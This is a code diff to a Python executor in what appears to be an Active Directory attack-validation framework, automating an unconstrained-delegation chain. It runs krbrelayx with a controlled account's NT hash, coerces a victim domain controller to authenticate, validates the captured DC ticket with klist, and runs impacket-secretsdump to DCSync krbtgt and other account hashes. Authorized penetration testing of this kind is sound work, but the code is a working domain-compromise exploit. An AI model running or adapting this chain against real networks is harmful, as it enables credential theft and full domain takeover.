@@ -4,9 +4,9 @@ Encodes the UNCONSTRAINED-DELEG recipe (claude-mem #66146 C5, recipe-known-not-r
 as a krbrelayx TGT-capture listener + coercion-trigger chain on the ADR-001
 :class:`ProcessManager` chassis, followed by a synchronous DCSync:
 
-    start krbrelayx on a controlled unconstrained host (<unconstrained_host>)
+    start krbrelayx with a controlled unconstrained service key and SPN hostname
     fire a coercion trigger at <victim_dc> -> the DC authenticates to us
-    poll for the captured <DC>$.ccache ARTIFACT (file_present_nonempty)
+    poll for a fresh ccache whose client is the coerced DC and server is its TGT
     impacket-secretsdump -k -no-pass  (DCSync with the captured DC TGT)
     stop listener
 
@@ -29,17 +29,18 @@ Scoring identity (the operator-supplied proof-truth facet): UNCONSTRAINED-DELEG
 keys on ``{host_id}`` for operator-supplied DCs. ``target_identity`` resolves the
 (overridable) ``victim_dc`` host through ``config.host_aliases``.
 
-UNVERIFIED ASSUMPTIONS (pin in-lab, mirroring adcs_esc1.py):
-* the krbrelayx listener invocation and the ``<DC>$.ccache`` artifact filename/path;
-* the coercion-trigger invocation; the secretsdump ``-k -no-pass`` DCSync success
-  marker (krbtgt / "Dumping Domain Credentials" / a ``:::`` hash line). If the real
-  paths/markers differ the chain gets no positive artifact/marker and honestly
-  reports not-proved/inconclusive.
+UNVERIFIED ASSUMPTIONS (pin in-lab):
+* the supplied service key corresponds to an unconstrained-delegation account
+  whose SPN matches the operator-supplied callback DNS name;
+* the coercion-trigger invocation and krbrelayx cache output.
+  The cache must pass `klist` principal/TGT validation and secretsdump must
+  return a complete krbtgt record. A banner alone never proves DCSync.
 """
 from __future__ import annotations
 
 import re
 from pathlib import Path
+from tempfile import TemporaryDirectory
 from typing import Any, Optional
 
 from ..recommend import ParamSpec, ParamValue, values
@@ -53,31 +54,43 @@ from .process_manager import poll_for_capture
 from .coercion import COERCION_METHODS, coercion_trigger_argv, machine_account, _short_name
 
 
-# ---- UNVERIFIED DCSync success marker (see module docstring) ------------------
-# A DCSync returned replication data: a krbtgt entry, the dump banner, or a
-# secretsdump hash line (``user:rid:lm:nt:::``). Presence only -- the matched
-# content lives only in the private reveal artifact, never the receipt.
-_RE_DCSYNC_OK = re.compile(
-    r"(krbtgt:\d|Dumping Domain Credentials|Kerberos keys grabbed|"
-    r"[^\s:]+:\d+:[0-9a-f]{32}:[0-9a-f]{32}:::)", re.I)
+_DEFAULT_PRINCIPAL = re.compile(r"(?im)^Default principal:\s*(\S+)")
+_TGT_PRINCIPAL = re.compile(r"(?i)\bkrbtgt/([^\s@]+)@([^\s]+)")
 
 
-def _captured_ccache(out_dir: Path, sam: str) -> Optional[str]:
-    """Return the captured ``<DC>$.ccache`` path if present+non-empty, else None.
+def _captured_ccache(ctx: ExecutorContext, run_dir: Path, sam: str,
+                     domain: str) -> Optional[str]:
+    """Accept a fresh, parseable cache for this exact machine and realm only.
 
-    Prefers the exact ``<sam>.ccache`` krbrelayx names the file; falls back to any
-    non-empty ``*.ccache`` in the run dir. The path is used in-process for the
-    DCSync (KRB5CCNAME) only -- it is SECRET and never stored in the receipt.
+    A private per-run directory prevents stale files from prior executions.
+    `klist` validates the ccache format and names before it can reach DCSync.
+    Its path and output remain runtime-only.
     """
-    exact = out_dir / f"{sam}.ccache"
-    if file_present_nonempty(str(exact)):
-        return str(exact)
-    try:
-        for p in out_dir.glob("*.ccache"):
-            if file_present_nonempty(str(p)):
-                return str(p)
-    except OSError:
-        pass
+    realm = domain.upper()
+    for path in sorted(run_dir.rglob("*.ccache")):
+        try:
+            if path.is_symlink() or not path.resolve().is_relative_to(run_dir.resolve()):
+                continue
+        except OSError:
+            continue
+        if not file_present_nonempty(str(path)):
+            continue
+        valid = ctx.runner.run(["klist", "-s", "-c", str(path)],
+                               env={"LC_ALL": "C"}, timeout=ctx.config.tool_timeout_s)
+        if valid.returncode != 0 or valid.error or valid.timed_out:
+            continue
+        result = ctx.runner.run(["klist", "-c", str(path)],
+                                env={"LC_ALL": "C"}, timeout=ctx.config.tool_timeout_s)
+        if result.returncode != 0 or result.error or result.timed_out:
+            continue
+        principal = _DEFAULT_PRINCIPAL.search(result.stdout or "")
+        if not principal or principal.group(1).casefold() != f"{sam}@{realm}".casefold():
+            continue
+        if not any(source.casefold() == realm.casefold()
+                   and target.casefold() == realm.casefold()
+                   for source, target in _TGT_PRINCIPAL.findall(result.stdout or "")):
+            continue
+        return str(path)
     return None
 
 
@@ -106,18 +119,17 @@ class UnconstrainedDelegExecutor(ValidationExecutor):
             ),
             ParamSpec(
                 name="unconstrained_host", kind="target_host",
-                description="The controlled host that has unconstrained delegation, "
-                            "where krbrelayx runs. Operator-supplied; empty = run on "
-                            "the local (framework) listener.",
+                description="DNS callback name with an SPN on the controlled "
+                            "unconstrained-delegation account; required.",
                 recommended="",
-                rationale="The operator's controlled unconstrained host (research "
-                          "3.1); no safe default, so the operator supplies it.",
-                required=False,
+                rationale="The KDC must issue a service ticket to a principal whose "
+                          "key the operator controls; no lab name is assumed.",
+                required=True,
             ),
             ParamSpec(
                 name="listener_host", kind="target_host",
-                description="Host the krbrelayx listener binds / the coercion points "
-                            "back at. Empty = framework-managed on the local interface.",
+                description="Local interface IP krbrelayx binds; empty uses the "
+                            "route to the configured DC. Coercion uses unconstrained_host.",
                 recommended="",
                 rationale="Framework-managed by default (ADR-001 Decision 2); "
                           "override for an operator-positioned listener.",
@@ -141,10 +153,11 @@ class UnconstrainedDelegExecutor(ValidationExecutor):
 
     def steps_preview(self, ctx, finding, params) -> list[str]:
         v = values(params)
-        listener = v.get("unconstrained_host") or v.get("listener_host") or "<local>"
+        listener = v.get("unconstrained_host") or "<required DNS callback>"
         sam = machine_account(v["victim_dc"])
         return [
-            f"start krbrelayx TGT-capture listener on {listener}",
+            f"start krbrelayx TGT-capture listener on {v.get('listener_host') or '<routed local IP>'} "
+            "with the current account's NT hash",
             f"coerce ({v['method']}) {v['victim_dc']} -> {listener}",
             f"poll for the captured {sam or '<DC>$'}.ccache artifact",
             "secretsdump -k -no-pass  (DCSync; replication_dump, non-mutating, no rollback)",
@@ -184,9 +197,17 @@ class UnconstrainedDelegExecutor(ValidationExecutor):
             steps.append(StepRecord(name=name, ok=ok, argv_display=redact_argv(argv),
                                     returncode=res.returncode if res else None, note=note))
 
-        callback_host = listener_host or unconstrained_host or netresolve.routed_listener_ip(cfg.dc_ip)
-        if not callback_host:
+        bind_ip = listener_host or netresolve.routed_listener_ip(cfg.dc_ip)
+        if not bind_ip:
             errors.append("listener_address_unavailable")
+            return finish_artifact(steps, gate, mutation, None, False, errors)
+        if (not unconstrained_host or not cfg.username or not cfg.nt_hash
+                or re.fullmatch(r"(?:\d{1,3}\.){3}\d{1,3}", unconstrained_host)):
+            errors.append("unconstrained_service_binding_required")
+            return finish_artifact(steps, gate, mutation, None, False, errors)
+        nt_hash = cfg.nt_hash.split(":")[-1]
+        if not re.fullmatch(r"[0-9a-fA-F]{32}", nt_hash):
+            errors.append("unconstrained_service_hash_invalid")
             return finish_artifact(steps, gate, mutation, None, False, errors)
 
         # Gate the active coercion op (non-mutating, but it drives traffic).
@@ -201,74 +222,81 @@ class UnconstrainedDelegExecutor(ValidationExecutor):
             gate["classifier"] = "approved"
             gate["op"] = "coerce"
 
-        # 1) start the krbrelayx TGT-capture listener (non-blocking). UNVERIFIED.
-        listener_argv = ["krbrelayx", "--target", victim_dc]
-        try:
-            handle = ctx.proc_manager.start(listener_argv, cwd=str(out_dir))
-        except OSError as exc:
-            record("start_listener", listener_argv, None, False, note=f"spawn failed: {exc}")
-            errors.append("listener_start_failed")
-            return finish_artifact(steps, gate, mutation, None, False, errors)
-        record("start_listener", listener_argv, None, True,
-               note=f"krbrelayx on {where}")
+        with TemporaryDirectory(prefix="unconstrained-", dir=out_dir) as private_dir:
+            run_dir = Path(private_dir)
+            # 1) start the krbrelayx TGT-capture listener (non-blocking).
+            listener_argv = ["krbrelayx", "-ip", bind_ip, "-l", str(run_dir),
+                             "-f", "ccache", "-hashes",
+                             "aad3b435b51404eeaad3b435b51404ee:" + nt_hash]
+            try:
+                handle = ctx.proc_manager.start(listener_argv, cwd=str(run_dir))
+            except OSError as exc:
+                record("start_listener", listener_argv, None, False, note=f"spawn failed: {exc}")
+                errors.append("listener_start_failed")
+                return finish_artifact(steps, gate, mutation, None, False, errors)
+            record("start_listener", listener_argv, None, True,
+                   note=f"krbrelayx on {where}")
 
-        def capture_tgt():
-            path = _captured_ccache(out_dir, sam)
-            for reveal in key_material(self.technique, "ccache", sam, path):
-                if reveal not in artifact["_reveal"]:
-                    artifact["_reveal"].append(reveal)
-            return path is not None
+            def capture_tgt():
+                path = _captured_ccache(ctx, run_dir, sam, cfg.domain)
+                for reveal in key_material(self.technique, "ccache", sam, path):
+                    if reveal not in artifact["_reveal"]:
+                        artifact["_reveal"].append(reveal)
+                return path is not None
 
-        # 2) fire the coercion trigger (synchronous) to make the DC authenticate.
-        try:
-            trig_argv = coercion_trigger_argv(method, victim_dc, callback_host, cfg)
-            res = ctx.runner.run(trig_argv, timeout=cfg.tool_timeout_s, cwd=str(out_dir))
-            fired = not (res.timed_out or res.error)
-            record("coerce_trigger", trig_argv, res, fired,
-                   note=f"method={method}" + ("" if fired else " (trigger did not run)"))
+            # 2) fire the coercion trigger (synchronous) to make the DC authenticate.
+            try:
+                trig_argv = coercion_trigger_argv(method, victim_dc, unconstrained_host, cfg)
+                res = ctx.runner.run(trig_argv, timeout=cfg.tool_timeout_s, cwd=str(run_dir))
+                fired = res.returncode == 0 and not res.timed_out and not res.error
+                record("coerce_trigger", trig_argv, res, fired,
+                       note=f"method={method}" + ("" if fired else " (trigger did not run)"))
 
-            # 3) poll for the captured <DC>$.ccache ARTIFACT.
-            _out, captured = poll_for_capture(
-                ctx.proc_manager, handle,
-                success=lambda _o: capture_tgt(),
-                interval_s=cfg.poll_interval_s, timeout_s=cfg.tool_timeout_s)
-        finally:
+                # 3) poll for the captured <DC>$.ccache ARTIFACT.
+                _out, captured = poll_for_capture(
+                    ctx.proc_manager, handle,
+                    success=lambda _o: capture_tgt(),
+                    interval_s=cfg.poll_interval_s, timeout_s=cfg.tool_timeout_s)
+            finally:
+                capture_tgt()
+                ctx.proc_manager.stop(handle)
+
+            ccache = _captured_ccache(ctx, run_dir, sam, cfg.domain)
             capture_tgt()
-            ctx.proc_manager.stop(handle)
+            captured = captured or (ccache is not None)
+            # Step note never carries the ccache path (it is secret-marked).
+            record("tgt_capture", listener_argv, RunResult(returncode=None), captured,
+                   note=f"captured {sam} TGT" if captured else "no TGT captured")
+            if not captured or ccache is None:
+                errors.append("unconstrained_no_tgt")
+                return finish_artifact(steps, gate, mutation, None, False, errors)
 
-        ccache = _captured_ccache(out_dir, sam)
-        capture_tgt()
-        captured = captured or (ccache is not None)
-        # Step note never carries the ccache path (it is secret-marked).
-        record("tgt_capture", listener_argv, RunResult(returncode=None), captured,
-               note=f"captured {sam} TGT" if captured else "no TGT captured")
-        if not captured or ccache is None:
-            errors.append("unconstrained_no_tgt")
-            return finish_artifact(steps, gate, mutation, None, False, errors)
+            # 4) DCSync with the captured DC TGT (secretsdump -k -no-pass). ------
+            # Presence-only: we test whether replication data came back, never store it.
+            dcsync_argv = ["impacket-secretsdump", "-k", "-no-pass", "-dc-ip", cfg.dc_ip,
+                           f"{cfg.domain}/{sam}@{victim_dc}"]
+            res = ctx.runner.run(dcsync_argv, timeout=cfg.tool_timeout_s,
+                                 env={"KRB5CCNAME": ccache}, cwd=str(run_dir))
+            hashes = dump_hashes(self.technique, (res.stdout or "") + "\n" + (res.stderr or ""))
+            artifact["_reveal"].extend(hashes)
+            dcsync_ok = bool(res.returncode == 0 and not res.error and not res.timed_out
+                             and any(r.principal.replace("/", "\\").rsplit("\\", 1)[-1]
+                                     .casefold() == "krbtgt"
+                                     for r in hashes))
+            record("dcsync", dcsync_argv, res, dcsync_ok,
+                   note="replication data returned" if dcsync_ok else "no replication data")
+            if not dcsync_ok:
+                errors.append("dcsync_failed")
+                return finish_artifact(steps, gate, mutation, None, False, errors)
 
-        # 4) DCSync with the captured DC TGT (secretsdump -k -no-pass). ------
-        # Presence-only: we test whether replication data came back, never store it.
-        dcsync_argv = ["impacket-secretsdump", "-k", "-no-pass", "-dc-ip", cfg.dc_ip,
-                       f"{cfg.domain}/{sam}@{victim_dc}"]
-        res = ctx.runner.run(dcsync_argv, timeout=cfg.tool_timeout_s,
-                             env={"KRB5CCNAME": ccache}, cwd=str(out_dir))
-        artifact["_reveal"].extend(dump_hashes(
-            self.technique, (res.stdout or "") + "\n" + (res.stderr or "")))
-        dcsync_ok = bool(_RE_DCSYNC_OK.search((res.stdout or "") + (res.stderr or "")))
-        record("dcsync", dcsync_argv, res, dcsync_ok,
-               note="replication data returned" if dcsync_ok else "no replication data")
-        if not dcsync_ok:
-            errors.append("dcsync_failed")
-            return finish_artifact(steps, gate, mutation, None, False, errors)
-
-        terminal_fact = proof.build_terminal_fact(
-            self.terminal_kind, ok=True,
-            predicate=(f"captured {sam}'s TGT via unconstrained delegation and used it "
-                       "for DCSync (krbtgt/replication data returned)"),
-            proof_token=proof.proof_token("UNCONSTRAINED-DELEG", cfg.domain, victim_dc,
-                                          sam, "dcsync_krbtgt"),
-            extra={"victim": sam, "method": method})
-        return finish_artifact(steps, gate, mutation, terminal_fact, True, errors)
+            terminal_fact = proof.build_terminal_fact(
+                self.terminal_kind, ok=True,
+                predicate=(f"captured {sam}'s TGT via unconstrained delegation and used it "
+                           "for DCSync (krbtgt/replication data returned)"),
+                proof_token=proof.proof_token("UNCONSTRAINED-DELEG", cfg.domain, victim_dc,
+                                              sam, "dcsync_krbtgt"),
+                extra={"victim": sam, "method": method})
+            return finish_artifact(steps, gate, mutation, terminal_fact, True, errors)
 
     @staticmethod
     def _artifact(steps, gate, mutation, terminal_fact, complete, errors) -> dict:
